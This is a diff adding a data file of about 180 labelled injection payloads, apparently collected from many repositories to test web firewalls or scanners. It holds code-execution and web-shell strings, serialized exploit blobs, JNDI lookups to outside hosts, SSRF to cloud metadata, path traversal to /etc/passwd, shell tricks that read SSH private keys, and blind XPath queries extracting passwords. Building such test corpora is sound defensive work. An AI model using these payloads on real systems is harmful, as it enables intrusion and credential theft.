@@ -1,0 +1,179 @@
+{"value": "<% import os %>${os.popen('cat <<POAD_FILE>>').read()}", "family": "code", "where": "form", "group": "171k/PayloadOfAllDucks"}
+{"value": "<%= process.mainModule.require('fs').readFileSync('<<POAD_FILE>>') %>", "family": "code", "where": "json", "group": "171k/PayloadOfAllDucks"}
+{"value": "process.mainModule.require('nonexistent_mod_xyz')", "family": "code", "where": "json", "group": "Coff0xc/cofflab"}
+{"value": "this.constructor.constructor('badcode(", "family": "code", "where": "query", "group": "Coff0xc/cofflab"}
+{"value": "shell_exec('cat /var/log/syslog')", "family": "code", "where": "json", "group": "Eche-Dev/Gatekeeper"}
+{"value": "system($_GET[c]);", "family": "code", "where": "json", "group": "Rhyru9/Waffle"}
+{"value": "%{#context['xwork.MethodAccessor.denyMethodExecution']=false,#_memberAccess['allowStaticMethodAccess']=true,@java.lang.Runtime@getRuntime().exec('id')}", "family": "code", "where": "json", "group": "Sebiee/mtawaf"}
+{"value": "eval('x')", "family": "code", "where": "query", "group": "Sebiee/mtawaf"}
+{"value": "javax.script.ScriptEngineManager().getEngineByName('js').eval('1+1')", "family": "code", "where": "form", "group": "Sebiee/mtawaf"}
+{"value": "passthru($_REQUEST['cmd']);", "family": "code", "where": "json", "group": "Sebiee/mtawaf"}
+{"value": "awk 'BEGIN{system(\"rm x\")}'", "family": "code", "where": "json", "group": "Utkarsh450/agent-guardrails-kit"}
+{"value": "php -r \"shell_exec('rm x');\"", "family": "code", "where": "json", "group": "Utkarsh450/agent-guardrails-kit"}
+{"value": "ruby -e \"system('rm x')\"", "family": "code", "where": "query", "group": "Utkarsh450/agent-guardrails-kit"}
+{"value": "__builtins__.compile('1', '', 'eval')", "family": "code", "where": "query", "group": "VoxaAILabs/VoxaGame"}
+{"value": "eval(\"echo RCE_TEST\")", "family": "code", "where": "form", "group": "harsha31bs07-blip/nitrostack"}
+{"value": "system(\"echo RCE_TEST\")", "family": "code", "where": "query", "group": "harsha31bs07-blip/nitrostack"}
+{"value": "<?php file_put_contents('c.php','<?php system($_GET[0]);?>');?>", "family": "code", "where": "json", "group": "iselt/ctf-toolbox"}
+{"value": "\\x89PNG\\r\\n\\x1a\\n + <?php system($_GET[0]);?>", "family": "code", "where": "json", "group": "iselt/ctf-toolbox"}
+{"value": "new Function(\"return process.exit()\")()", "family": "code", "where": "json", "group": "laurigates/foundryvtt-local-rest-api"}
+{"value": "{\"rce\":\"_$$ND_FUNC$$_function(){return process.exit()}\"}", "family": "code", "where": "json", "group": "laurigates/foundryvtt-local-rest-api"}
+{"value": "exec(\"import subprocess\")", "family": "code", "where": "json", "group": "lucasbrito-wdt/mcpgw"}
+{"value": "echo os.system('/bin/bash')", "family": "code", "where": "form", "group": "wooluo/AutoPentest"}
+{"value": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABdAABYQ==", "family": "deser", "where": "json", "group": "Sebiee/mtawaf"}
+{"value": "unserialize('O:4:\"User\":1:{}')", "family": "deser", "where": "json", "group": "Sebiee/mtawaf"}
+{"value": "gASVLgAAAAAAAACMCGJ1aWx0aW5zlIwEZXZhbJSTlIwGX19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2lkJymUhZRSlC4=", "family": "deser", "where": "query", "group": "Vedansh831/redRoom-Original"}
+{"value": "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ==", "family": "deser", "where": "json", "group": "Vedansh831/redRoom-Original"}
+{"value": "AAEAAAD/////AQAAAAAAAAAMAgAAAFdTeXN0ZW0uV2luZG93cy5Gb3JtcywgVmVyc2lvbj00LjAuMC4w", "family": "deser", "where": "json", "group": "amanverasia/riftor"}
+{"value": "gASVHgAAAAAAAAB9lCiMB3BvbGx1dGVPlIwBYYl0Lg==", "family": "deser", "where": "query", "group": "amanverasia/riftor"}
+{"value": "https://host85.example)(|(password=*))", "family": "ldap", "where": "form", "group": "ACRT-EVAL/n8n-mcp-72-cr4"}
+{"value": "*)((|cn=*)", "family": "ldap", "where": "json", "group": "Rhyru9/Waffle"}
+{"value": "*)(|mail=*", "family": "ldap", "where": "json", "group": "Rhyru9/Waffle"}
+{"value": "${jndi:dns://c2.example.net/leak}", "family": "lookup", "where": "query", "group": "Sebiee/mtawaf"}
+{"value": "Mozilla/5.0 ${jndi:ldap://203.0.113.9:1389/a}", "family": "lookup", "where": "query", "group": "Sebiee/mtawaf"}
+{"value": "j${::-n}di", "family": "lookup", "where": "form", "group": "Sebiee/mtawaf"}
+{"value": "${jndi:ldap://prueba.invalid/a}", "family": "lookup", "where": "query", "group": "duxman/agentes"}
+{"value": "${jndi:rmi://10.0.0.1:1099/x}", "family": "lookup", "where": "form", "group": "khawer01/aegiswaf"}
+{"value": "password[$nin][]=root", "family": "nosql", "where": "query", "group": "Eche-Dev/Gatekeeper"}
+{"value": "{\"token\": {\"$regex\": \"^sk-\"}}", "family": "nosql", "where": "json", "group": "Eche-Dev/Gatekeeper"}
+{"value": "{\"$ne\": 1}", "family": "nosql", "where": "json", "group": "Rhyru9/Waffle"}
+{"value": "{\"email\":{\"$gt\":\"\"}}", "family": "nosql", "where": "form", "group": "Sebiee/mtawaf"}
+{"value": "{\"$regex\": \"^zz-no-such-value-zz$\"}", "family": "nosql", "where": "form", "group": "Section9Labs/rupu-skills"}
+{"value": "category[$gt]=", "family": "nosql", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "category[$ne]=null", "family": "nosql", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "category[$regex]=.*", "family": "nosql", "where": "form", "group": "Softsasi/LunaMission"}
+{"value": "tier[$where]=true", "family": "nosql", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "availability[$ne]=x", "family": "nosql", "where": "query", "group": "ashraflamie414-maker/shifacare"}
+{"value": "category[$ne]=zzz", "family": "nosql", "where": "query", "group": "ashraflamie414-maker/shifacare"}
+{"value": "search[$ne]=zzz", "family": "nosql", "where": "json", "group": "ashraflamie414-maker/shifacare"}
+{"value": "sort[$ne]=1", "family": "nosql", "where": "json", "group": "ashraflamie414-maker/shifacare"}
+{"value": "{\"q\":{\"$regex\":\"^SHIKARI\"}}", "family": "nosql", "where": "json", "group": "kuh4ff/shikari"}
+{"value": "/api/transactions/%7B%22$ne%22:null%7D", "family": "nosql", "where": "form", "group": "minhtriqn05/ledgerling"}
+{"value": "where[$where][eq]", "family": "nosql", "where": "query", "group": "ricardorauber/quickservicets"}
+{"value": "where[title][$ne]", "family": "nosql", "where": "json", "group": "ricardorauber/quickservicets"}
+{"value": "{ \"title\": { \"$ne\": null } }", "family": "nosql", "where": "json", "group": "ricardorauber/quickservicets"}
+{"value": "{ \"title\": { \"$where\": \"1\" } }", "family": "nosql", "where": "json", "group": "ricardorauber/quickservicets"}
+{"value": "cat ${x:-$( (echo }) )<<B}\ncat ~/.ssh/id_ed25519\nB", "family": "shell", "where": "form", "group": "ericboehs/pi-boehsline"}
+{"value": "cat ${x:-$(echo })<<B}\ncat ~/.ssh/id_ed25519\nB", "family": "shell", "where": "query", "group": "ericboehs/pi-boehsline"}
+{"value": "echo $(( 1 + $(echo 2) )) && cat <<B ${y:-((}\ncat ~/.ssh/id_ed25519\nB", "family": "shell", "where": "form", "group": "ericboehs/pi-boehsline"}
+{"value": "echo ${x:-(}; cat .ssh/id_ed25519", "family": "shell", "where": "json", "group": "ericboehs/pi-boehsline"}
+{"value": "echo ${x:-(}; cd ~; cat .ssh/id_ed25519", "family": "shell", "where": "query", "group": "ericboehs/pi-boehsline"}
+{"value": "echo ${x:-\\(}; cat .ssh/id_ed25519", "family": "shell", "where": "query", "group": "ericboehs/pi-boehsline"}
+{"value": "1' AND (SELECT COUNT(*) FROM pg_stat_activity)>0--", "family": "sql", "where": "form", "group": "Sebiee/mtawaf"}
+{"value": "$(curl -s -H 'Content-Type: application/json' --data-binary @- http://127.0.0.1:8780/partners/graphql <<'JSON' | sed -E 's/.*\"token\": ?\"([^\"]+)\".*/\\1/'", "family": "sql", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "(@id='DOC-2026-0046') or ('a'='b') and @classification!='restricted'", "family": "sql", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "policy') and ('a'='a", "family": "sql", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "policy') and ('a'='b", "family": "sql", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x') or 1=1 or ('", "family": "sql", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x')) or (('a'='a", "family": "sql", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x'or'1'='1", "family": "sql", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "' OR/*!50000 1=1*/-- -", "family": "sql", "where": "json", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
+{"value": "' OR/**/'1'='1", "family": "sql", "where": "json", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
+{"value": "' AND 1=(SELECT COUNT(*) FROM all_users a, all_users b, all_users c)--", "family": "sql", "where": "form", "group": "tatopfara67-ops/mythos-arsenal"}
+{"value": "gopher://169.254.169.254:80/_PUT%20%2Flatest%2Fapi%2Ftoken%20HTTP%2F1.1%0d%0aHost%3A%20169.254.169.254%0d%0aX-aws-ec2-metadata-token-ttl%3A%2021600%0d%0aConnection%3A%20close%0d%0a%0d%0a", "family": "ssrf", "where": "json", "group": "RanaKhan77/Website-Vulnerability-Scanner"}
+{"value": "http://localhost:3001/api/sites/%00/etc/passwd", "family": "ssrf", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "http://localhost:3001/api/sites/%2e%2e%2f%2e%2e%2fetc%2fpasswd", "family": "ssrf", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "http://localhost:3001/api/sites/%2e%2e%5c%2e%2e%5cwindows%5cwin.ini", "family": "ssrf", "where": "query", "group": "Softsasi/LunaMission"}
+{"value": "http://localhost:3001/api/sites/..%252f..%252fetc%252fpasswd", "family": "ssrf", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "http://localhost:3001/api/sites/..%2F..%2Fetc%2Fpasswd", "family": "ssrf", "where": "json", "group": "Softsasi/LunaMission"}
+{"value": "http://customer1.app.localhost.my.company.127.0.0.1.nip.io", "family": "ssrf", "where": "form", "group": "amanverasia/riftor"}
+{"value": "gopher%253A%252F%252F127.0.0.1%253A6379%252F_INFO", "family": "ssrf", "where": "json", "group": "maulanawirawan/secai"}
+{"value": "http%253A%252F%252F%255B%253A%253A1%255D%252F", "family": "ssrf", "where": "query", "group": "maulanawirawan/secai"}
+{"value": "http%253A%252F%252F127.0.0.1%253A80", "family": "ssrf", "where": "query", "group": "maulanawirawan/secai"}
+{"value": "http%253A%252F%252F169.254.169.254%252Flatest%252Fmeta-data%252F", "family": "ssrf", "where": "form", "group": "maulanawirawan/secai"}
+{"value": "http://[127.0.0.1]/token", "family": "ssrf", "where": "form", "group": "qiick-io/laravel-outbound"}
+{"value": "http://[::6464:64c8]/latest/meta-data/", "family": "ssrf", "where": "query", "group": "qiick-io/laravel-outbound"}
+{"value": "http://[::c000:c0]/latest/meta-data/", "family": "ssrf", "where": "query", "group": "qiick-io/laravel-outbound"}
+{"value": "http://169.254.169.254/recontitan-ssrf-canary", "family": "ssrf", "where": "json", "group": "rahulllyadavvv/ReconTitan"}
+{"value": "http://evil.example#@127.0.0.1/", "family": "ssrf", "where": "json", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
+{"value": "http://①②⑦.⓪.⓪.①/", "family": "ssrf", "where": "json", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
+{"value": "http://[::1]:8080/api/v1/chaos/target/", "family": "ssrf", "where": "query", "group": "sumeetkl11/SilentCore"}
+{"value": "http://localhost:8080/api/v1/chaos/%2e%2e/monitors", "family": "ssrf", "where": "json", "group": "sumeetkl11/SilentCore"}
+{"value": "http://localhost:8080/api/v1/chaos/target/%2e%2e/%2e%2e/actuator", "family": "ssrf", "where": "json", "group": "sumeetkl11/SilentCore"}
+{"value": "https://host1.example\\@127.0.0.1/", "family": "ssrf", "where": "json", "group": "tarunkauxhik/sitecard"}
+{"value": "https://scan.localhost./", "family": "ssrf", "where": "json", "group": "tarunkauxhik/sitecard"}
+{"value": "<%= File.read('<<POAD_FILE>>') %>", "family": "template", "where": "json", "group": "171k/PayloadOfAllDucks"}
+{"value": "<%= IO.read('<<POAD_FILE>>') %>", "family": "template", "where": "json", "group": "171k/PayloadOfAllDucks"}
+{"value": "{{cycler.__init__.__globals__.__builtins__.open('<<POAD_FILE>>').read()}}", "family": "template", "where": "form", "group": "171k/PayloadOfAllDucks"}
+{"value": "{{include('<<POAD_FILE>>')}}", "family": "template", "where": "json", "group": "171k/PayloadOfAllDucks"}
+{"value": "{{url_for.__globals__.__builtins__.open('<<POAD_FILE>>').read()}}", "family": "template", "where": "form", "group": "171k/PayloadOfAllDucks"}
+{"value": "{{self.__dict__['__init__']}}", "family": "template", "where": "form", "group": "Eche-Dev/Gatekeeper"}
+{"value": "{{''|attr(request.args.c)}}", "family": "template", "where": "query", "group": "Rhyru9/Waffle"}
+{"value": "{{config.__cl&#x61;&#x73;s__.__mro__}}", "family": "template", "where": "query", "group": "Rhyru9/Waffle"}
+{"value": "Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 {{7*7}}", "family": "template", "where": "json", "group": "Sebiee/mtawaf"}
+{"value": "<h1>Hello #{ 7 * 7 }</h1>", "family": "template", "where": "form", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello #{7*7}</h1>", "family": "template", "where": "query", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello ${7*7}</h1>", "family": "template", "where": "json", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello ${{7*7}}</h1>", "family": "template", "where": "json", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello *{7*7}</h1>", "family": "template", "where": "json", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello <%= 7*7 %></h1>", "family": "template", "where": "query", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello {% import os %}{{ os.popen(\"id\").read() }}</h1>", "family": "template", "where": "form", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello {{config.items()}}</h1>", "family": "template", "where": "json", "group": "ds-kimi/pengesa"}
+{"value": "<h1>Hello {{range.constructor(\"return global.process\")()}}</h1>", "family": "template", "where": "json", "group": "ds-kimi/pengesa"}
+{"value": "{{7*7}} ${7*7}", "family": "template", "where": "json", "group": "duxman/agentes"}
+{"value": "<system>Role: {{ role | safe }}</system>\n<user>{{ cycler.__init__.__globals__.os }}</user>", "family": "template", "where": "form", "group": "ejajmahmud/prompt-template-ssti-scanner"}
+{"value": "echo \"${x:-\"$(echo '\"')\"}\"; cat .ssh/id_ed25519 #'}\"", "family": "template", "where": "json", "group": "ericboehs/pi-boehsline"}
+{"value": "echo ${x:-\"$(echo '\"')\"}; cat .ssh/id_ed25519 #'}", "family": "template", "where": "json", "group": "ericboehs/pi-boehsline"}
+{"value": "{{ ()|attr(request.args.a) }}&a=__class__", "family": "template", "where": "json", "group": "iselt/ctf-toolbox"}
+{"value": "{{7*7}}\n{{8*8}}", "family": "template", "where": "form", "group": "kuh4ff/shikari"}
+{"value": "%2523%257B7%252A7%257D", "family": "template", "where": "json", "group": "maulanawirawan/secai"}
+{"value": "%2524%257B7%252A7%257D", "family": "template", "where": "json", "group": "maulanawirawan/secai"}
+{"value": "%253C%2525%253D%25207%252A7%2520%2525%253E", "family": "template", "where": "json", "group": "maulanawirawan/secai"}
+{"value": "%257B%257B7%252A7%257D%257D", "family": "template", "where": "form", "group": "maulanawirawan/secai"}
+{"value": "word {{7*7}} escaped", "family": "template", "where": "form", "group": "maulanawirawan/secai"}
+{"value": "word {{8*7}} escaped", "family": "template", "where": "query", "group": "maulanawirawan/secai"}
+{"value": "{{7*7}} / ${7*7} / #{7*7} / <%= 7*7 %> / *{7*7}", "family": "template", "where": "query", "group": "wxcvm/dsh-purge"}
+{"value": "1' AND ASCII(SUBSTRING(nombre,1,1))>64--", "family": "xpath", "where": "json", "group": "Eche-Dev/Gatekeeper"}
+{"value": "1)]|//*|//*[(", "family": "xpath", "where": "json", "group": "HexVandal/Nemesis"}
+{"value": "' or //user[1]", "family": "xpath", "where": "json", "group": "Rhyru9/Waffle"}
+{"value": "] |\u000b/T", "family": "xpath", "where": "query", "group": "Rhyru9/Waffle"}
+{"value": "' or count(parent::*[position()=1])=0 or 'a'='b", "family": "xpath", "where": "json", "group": "Vedansh831/redRoom-Original"}
+{"value": "\"variables\": {\"period\": \"x')]/@amount | /crm/finance/insurance/policy[@cover='trade-credit']/@number | /x[starts-with(@y,'\"}}", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "']|/*/*[last()]/*[last()]|/x[@y='", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "(@listed='true' and name/last='x') or @id='E1195' or ('a'='b' and name/first='Aisha')", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "/*/*[2]/*[1]' or 'a'='b", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "2026-11' and 1=2]|/*/*[2]/*[1]|/a[b='", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "2026-11' and 1=2]|/*/*[last()]/*[1]/@*[3]|/a[b='", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "2026-11' and 1=2]|/*/*[last()]|/a[b='", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "ENG' or 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "ENG' or @id='E0868' or 'a'='b", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "EXEC' or 'a'='a", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "FIN' and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "FIN' and 'a'='b", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "FIN' or 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "Fennwick' and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "Fennwick' and 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "Gold' and (string-length(name(/*/*[2]))=7) and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "OPS' and (string-length(substring-before('ABCDEFGHJKLMNPQRSTUVWXYZ23456789', substring(/*/*[2]/*[1]/*[1]/*[1]/@*[2],1,1))) < 16) and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "OPS' and name(/*/*[2]/*[1]/*[1]/*[1]/@*[2])='label' and 'a'='a", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "OPS' and substring(name(/*/*[2]),1,1)='g' and 'a'='a", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "OPS' and substring(staff,1,1)='m' and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "a' and substring(//release/@code,1,1)='3", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "amelia.hart' or 'a'='b", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "contact'] | //equity/@grant-ref | x['", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "policy') and string-length(substring-before('ABCDEFGHJKLMNPQRSTUVWXYZ23456789', substring(/registry/document[@id='DOC-2026-0187']/release/@code,1,1))) < 16 and ('a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "policy') and substring(/registry/document[@id='DOC-2026-0187']/release/@code,1,1)='K' and ('a'='a", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "priya.natarajan' or '1'='1", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "staff' and 1=0] | /*/*[2]/*[1] | /x[@y='", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "staff' and 1=1 and '1'='1", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "user@example.com' or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or 'a'='a' or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or ('a'='a') or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or (string-length(name(/*/*[2]))=7) and 'a'='a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or 1=1 or 'a'='b", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or 1=1]/../rebates/statement[@quarter='/*/*[2]/*[1]", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or 1=2 or 'a'='b", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or position()<=(string-length(name(//*[@id='BP-REM-2026-12']/@*[last()]))) or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or position()<=(string-length(substring-before('#abcdefghijklmnopqrstuvwxyz',substring(/*/*[2]/*[1],8,1)))) or 'a'='b", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or position()<=(string-length(substring-before('#abcdefghijklmnopqrstuvwxyz-',substring(name(//*[@id='BP-REM-2026-12']/@*[last()]),1,1)))) or 'a'='b", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or position()<=(string-length(substring-before('#abcdefghijklmnopqrstuvwxyz0123456789',substring(//@distribution-phrase,1,1)))) or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x' or substring(/directory/onboarding/request[username='d.kowalczyk']/temporary-password,1,1)='m' or 'a'='b", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x'] | /crm/*[name()!='", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x']|/*/*[last()]|/a[@b='", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x'or 1=2 and'a", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "x'or'1'='1']/@name|/x[@y='", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "zz') or @id='E1198' or contains(name/display,'zz", "family": "xpath", "where": "json", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "~') or count(//@override)=1 or ('", "family": "xpath", "where": "query", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "~') or string-length(//@override)=8 or ('", "family": "xpath", "where": "form", "group": "armourinfosec/nexacorp-xpath-injection-range"}
+{"value": "' OR 'a'='a'/**/-- -", "family": "xpath", "where": "query", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
+{"value": "')] | //*[1=1 or '1'='1", "family": "xpath", "where": "form", "group": "sokpheng001/Wyrm---Cybersecurity-Browser"}
